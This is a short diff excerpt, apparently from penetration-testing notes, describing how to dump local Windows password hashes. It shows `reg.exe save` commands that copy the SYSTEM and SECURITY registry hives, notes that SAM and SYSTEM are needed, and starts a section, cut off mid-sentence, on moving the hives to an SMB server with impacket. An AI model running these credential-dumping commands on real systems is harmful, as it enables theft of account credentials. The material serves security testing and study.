@@ -22,4 +22,8 @@ reg.exe save hklm\system C:\system.save
 reg.exe save hklm\security C:\security.save
 ```
 
-- To dump hashes of a local user, only `HKLM\SAM` and `HKLM\SY`
+- To dump hashes of a local user, only `HKLM\SAM` and `HKLM\SYSTEM` are needed
+
+#### Moving hives to SMB server
+
+- Use impacket's `smbserver.py` to get move the 
